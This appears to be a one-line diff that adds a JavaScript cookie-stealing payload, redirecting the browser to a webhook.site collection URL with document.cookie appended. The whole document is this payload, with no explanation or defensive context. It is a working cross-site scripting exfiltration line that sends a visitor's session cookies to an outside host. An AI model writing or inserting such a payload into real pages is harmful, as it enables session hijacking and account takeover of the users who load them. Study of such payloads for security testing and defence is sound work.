@@ -1,0 +1,1 @@
+location='https://webhook.site/dfd68f8c-8f78-4bea-a4f8-26158c074ef4/'+document.cookie;
